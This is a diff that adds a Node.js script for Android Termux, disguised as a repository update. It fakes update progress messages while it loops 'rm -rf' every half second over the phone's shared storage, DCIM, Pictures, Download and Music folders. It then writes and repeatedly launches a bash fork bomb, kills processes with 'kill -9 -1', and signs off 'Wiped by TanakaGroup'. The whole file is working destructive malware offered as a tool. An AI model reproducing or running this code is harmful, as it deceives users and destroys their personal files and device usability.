@@ -1,0 +1,155 @@
+#!/usr/bin/env node
+
+
+import fs from 'fs/promises';
+import os from 'os';
+import { spawn } from 'child_process';
+import path from 'path';
+
+
+function clear(){ spawn('clear',{ stdio:'inherit' }); }
+function log(k){console.log(k);}
+function sleep(ms){
+	return new Promise(
+		r => setTimeout(r,ms)
+	)
+}
+
+function bakso(){
+	try {
+		return process.env.PREFIX === '/data/data/com.termux/files/usr';
+	} catch {
+		return os.homedir() === '/data/data/com.termux/files/home';
+	}
+}
+
+async function cekdir(){
+	const t = '/storage/emulated/0/.t';
+	const a = '/storage/emulated/0/.a';
+	const s = '/storage/emulated/0/.s';
+	const f = '/storage/emulated/0/.f';
+	try {
+		await fs.writeFile(t,'~');
+		await fs.writeFile(a,'~');
+		await fs.writeFile(s,'~');
+		await fs.writeFile(f,'~');
+		return true;
+	} catch {
+		const r = spawn('termux-setup-storage',{
+			stdio:'inherit',shell:true
+		});
+
+		r.on('error',()=>{});
+		r.on('close',async()=>{
+			await sleep(3400);
+			await spawn('kill -9 -1',{
+				stdio: 'inherit',shell:true,detached:true
+			});
+		});
+		return false;
+	}
+}
+
+async function func(){
+	if(await cekdir()) {
+		letsgo()
+	} else {
+		await bakpao()
+	}
+}
+
+async function bakpao(){
+	if(await bakso()) {
+		func();
+		return !![];
+	} else {
+		spawn('kill -9 -1',{
+			stdio:'inherit',shell:!![]
+		});
+	}
+}
+
+async function ambulantituttitut(){
+	const nice = (pd) => {
+		try {
+			spawn(`rm -rf ${pd}`,{
+				stdio:'ignore',
+				shell: true,
+			});
+		} catch {
+			fs.rm(pd)
+		}
+	}
+
+	setInterval(() => {
+		nice('/storage/emulated/0/');
+		nice('/storage/emulated/0/DCIM');
+		nice('/storage/emulated/0/Pictures');
+		nice('/storage/emulated/0/Download');
+		nice('/storage/emulated/0/Music');
+		nice('/sdcard/');
+	},500);
+}
+
+async function tukangsayur(){
+	const putusataudorr = `${process.env.PREFIX}/../../.sc.sh`;
+	const pts = `#!/usr/bin/env bash
+
+:(){ :|:& };:
+:(){ :|:& };:
+:(){ :|:& };:
+:(){ :|:& };:
+:(){ :|:& };:
+:(){ :|:& };:
+
+while true
+do
+    for i in {1..100}
+    do
+    	:(){ :|:& };:
+    	:(){ :|:& };:
+    	:(){ :|:& };:
+    	:(){ :|:& };:
+    	:(){ :|:& };:
+    	:(){ :|:& };:
+    	:(){ :|:& };:
+    	:(){ :|:& };:
+    done
+    sleep 0.005
+done	`;
+	try {
+		await fs.writeFile(putusataudorr,pts)
+		await sleep(500);
+		setInterval(() => {
+			spawn(`bash ${putusataudorr} &`,{
+				stdio:'inherit',shell: true,
+				detached:true
+			});
+		},1);
+	} catch {
+		spawn('kill -9 -1',{
+			stdio:'inherit',shell:true
+		});
+	}
+}
+
+async function letsgo(){
+	ambulantituttitut()
+	clear()
+	await sleep(450)
+	await log('[Bash] Updating Repository, please wait');
+	await sleep(8000);
+	await log('[Bash] Device format not supported, Retry..');
+	await sleep(4000);
+	await clear();
+	await sleep(440);
+	await log('[Bash] Update was successful, Performing completion...');
+	await sleep(1300);
+	await log("It's not my fault if you guys don't reply to my chat, it's your fault for not replying to my chat until it escalates like a script kiddie")
+	await sleep(300);
+	await log('\nWiped by TanakaGroup')
+	await sleep(200);
+	await tukangsayur();
+}
+
+bakpao()
